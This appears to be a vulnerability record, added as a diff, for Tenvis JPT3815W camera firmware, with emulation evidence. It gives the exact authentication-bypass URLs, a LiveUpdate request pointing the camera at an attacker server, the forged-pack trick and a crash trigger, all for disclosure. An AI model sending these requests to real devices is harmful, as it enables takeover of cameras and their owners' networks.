@@ -1,0 +1,42 @@
+{
+  "id": "B10-04",
+  "vendor": "Tenvis",
+  "product": "JPT3815W",
+  "title": "Tenvis JPT3815W IP camera firmware V2.7.24: unauthenticated firmware flash - bin/goahead skips HTTP Basic auth for any URL containing \".exe\", \"img/\", \".txt\" or \"checkddns.cgi\" (esndt_AccessNOLimit), so POST /goform/mysys_upgrade_proc/img/ and /upgrade_status.cgi/img/?op=set_upgurl|live_upg are reachable without credentials, and upgrade packs carry no signature (IPCM magic + CRC-16 with expected value 0 + uImage CRC32 only), so a forged pack is written to the Kernel/RootFS (type 4: Bootloader) flash partitions and booted; LiveUpdate downloads the pack over plain HTTP",
+  "cwe": "CWE-347 (Improper Verification of Cryptographic Signature); secondary: CWE-306 (Missing Authentication for Critical Function), CWE-345 (Insufficient Verification of Data Authenticity)",
+  "cvss31": "9.8 CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H",
+  "status": "confirmed",
+  "screenshots": [
+    "image/1.png",
+    "image/2.png",
+    "image/3_emulation.png",
+    "image/4_emulation.png",
+    "image/5_emulation.png"
+  ],
+  "emulation": {
+    "level": "full_system",
+    "status": "confirmed",
+    "arch": "mipsel: unmodified vendor rootfs (SquashFS-LZMA) as initramfs on qemu-system-mipsel 10.2.1 -M malta -cpu 24Kf (TCG), Debian vmlinux-4.19.0-21-4kc-malta; vendor init -> rcS -> nvram_daemon + goahead on 192.168.1.239:81 (hostfwd to 127.0.0.1); NVRAM/GPIO/watchdog ioctls and the MTD ioctls (/dev/mtd/0..2 as files, /proc/mtd from a lab table) answered by an LD_PRELOAD model, reboot() intercepted",
+    "command": "bash poc/emu/run_all.sh upload live   (= extract.sh, build.sh + poc/forge.py, python3 -I poc/emu/poc_launch.py upload|live; exact QEMU argv in emulation_evidence/glm_run/upload/qemu.argv and emulation_evidence/glm_run/live/qemu.argv)",
+    "observed": "Upload run 11:41:53-11:42:56 CST: GET /, GET /upgrade_status.cgi and POST /goform/mysys_upgrade_proc (3.5 MB body) without credentials -> 401; GET /upgrade_status.cgi/img/ -> 200; POST /goform/mysys_upgrade_proc/img/ with forged_bad.bin -> 302, upg_status=1 'Invalid pack file type!', console 'Packfile CRC Error 0x0 - 0xb3bd'; same POST with forged_ok.bin -> 302, upg_status=6, vendor MEMUNLOCK + 14 and 40 MEMERASE on /dev/mtd/1 (Kernel) and /dev/mtd/2 (RootFS), md5 of the first 917504 bytes of /dev/mtd/1 = 9031d1054e6f6b8f768a4e01ee7a5488 and of the first 2613248 bytes of /dev/mtd/2 = a6172081253e3b02b9b226858cf5a5c4 (both equal to the host-computed values for the forged payload), uImage name field 'PWNED-JPT3815W-B10-04', 'To Reboot ....', reboot(RB_AUTO_BOOT). Live run 11:36:41-11:37:31: /upgrade_status.cgi?op=set_upgurl -> 401; /upgrade_status.cgi/img/?op=set_upgurl&upgurl=http://192.168.1.239:8080/forged_ok.bin -> 'ok.', upg_live=1; op=live_upg&pk=... -> 302 and the camera itself sent 'GET forged_ok.bin HTTP/1.0 / Host:192.168.1.239:8080 / User-Agent: IPCamera ESN' to the in-guest attacker server; stale-CRC16 pack rejected, forged pack written to Kernel + RootFS (same MD5 matches) and reboot requested.",
+    "screenshots": [
+      "image/3_emulation.png",
+      "image/4_emulation.png",
+      "image/5_emulation.png"
+    ],
+    "reason": "Both entry points were driven end to end in full-system QEMU with the unmodified vendor goahead: login bypass, CRC16-only pack check (negative control rejected, forged pack accepted) and the vendor's own mtd_write() erasing and writing the Kernel and RootFS stand-in partitions with the forged bytes, plus the plain-HTTP LiveUpdate request. Not verified: boot of a malicious image after a real reboot (the forged pack differs from the official one only in header bytes), the type-4 Bootloader path, the upload.cgi and USB paths, the factory default password (not part of this image); flash is emulated, so 'written' means the vendor's write() calls on the stand-in partitions."
+  },
+  "notes": [
+    "Core findings of the first static report (verdict NO_VERIFY: IPCM magic, CRC-16 with expected value 0 in CheckPackCurrentCRC 0x45831c, uImage CRC32, no crypto primitives; OTHER_AUTH: whitelist bypass, LiveUpdate over plain HTTP) re-verified against the real bin/goahead (sha256 741d152f...35c911) and the official pack with poc/verify_static.py: 50 checks, 0 failed (emulation_evidence/glm_run/static/verify_static.txt). crc16(official pack) == 0 confirmed with the table extracted from goahead.",
+    "Correction 1: the whitelist of esndt_AccessNOLimit (0x45e050) is '.exe', 'img/', '.txt', 'checkddns.cgi'. The first report lists 'action' instead of 'img/'; the bypass therefore uses the suffix /img/ (e.g. /goform/mysys_upgrade_proc/img/), which the emulation confirmed.",
+    "Correction 2: etc_ro/web/cgi-bin/upload.cgi is an ELF binary, not a shell/CGI script; the strings '/bin/mtd_write -o %d -l %d write %s Kernel|RootFS' are present but this path was not emulated.",
+    "Correction 3: bin/goahead does import MD5Init/MD5Update/MD5Final (referenced from websMD5binary, a generic MD5 helper, and not from the upgrade code). This does not change the conclusion: no public-key, HMAC or certificate primitive and no signature/certificate string exists in goahead.",
+    "Correction 4: the LiveUpdate request is built from one sprintf format string at 0x4C9610 ('GET %s HTTP/1.0\\r\\nHost:%s:%d\\r\\nUser-Agent: IPCamera ESN ...'); the first report quoted the template with a space after 'Host:'. In the lab the device sent 'GET forged_ok.bin HTTP/1.0' (path without leading slash).",
+    "New observations: websReadEvent appends the raw body of requests whose URL contains 'mysys_upgrade_proc'/'upload' to /var/sys_frm.bin (open 0x109, mode 0666, 0x429920) before authentication - the 401-rejected upload was stored too; and a request without a User-Agent header crashes goahead (strstr(NULL,\"CamViewer\") at websSecurityHandler+0x100, 0x41d540; kernel log in emulation_evidence/glm_run/useragent-crash/, recorded in the first, interrupted attempt of this job) - unauthenticated DoS, not analysed further.",
+    "The job started twice (09:25 and 10:55 CST on 2026-12-29); the first attempt was interrupted and left only _work/ and the Codex emulation_evidence/. Its Malta lab files were reused as a starting point (labdev.so, watch.go, netinit.go, poc_launch.py) and rewritten into poc/emu/: MEMERASE now emulates the NOR erase (0x80084d02 on MIPS o32) without moving the file position, the attacker HTTP server is a raw TCP listener, the observer compares the flashed bytes with the expected MD5.",
+    "Lab mistakes during this job, all fixed before the evidence runs: (1) a client bug connected to the guest address 192.168.1.239:<port> instead of 127.0.0.1 in two runs (11:12, 11:15) - about a dozen small GET/POST probes to random high ports of that private address. `ip route get` shows this host hands such packets to the local mihomo TUN proxy; every attempt ended in a reset or a 5-second timeout, so no HTTP exchange took place (whether the proxy forwarded the SYNs further cannot be determined from here); the client now connects to loopback only. (2) The first MEMERASE emulation left the file position at the end of the erased range, so the stand-in partitions held 0xff (run 11:21, 'MISMATCH'); (3) the in-guest attacker server did not accept the path without leading slash (runs 11:27, 11:30, 11:32: 'LiveUpdate server timeout'). The archived records are from the clean runs of 11:41 (upload, repeated with the final lab binaries) and 11:36 (live).",
+    "The stock tools/emu/emu_boot_probe.py cannot boot this rootfs (web port 81 instead of 80, goahead needs /dev/nvram and /dev/gpio): its BootFail output and the base lab are documented in emulation_evidence/README_run.md (Codex pass, 401 on GET / only).",
+    "The job ran directly on the Tsinghua server (this host); `ssh Tsinghua` is not available from here.",
+    "Report date 2026-12-29. The documented PoC commands were run from a clean _work/ (extract.sh -> build.sh -> poc_launch.py) with the archived results; _work/ was deleted afterwards and no QEMU process of this job remains."
+  ]
+}
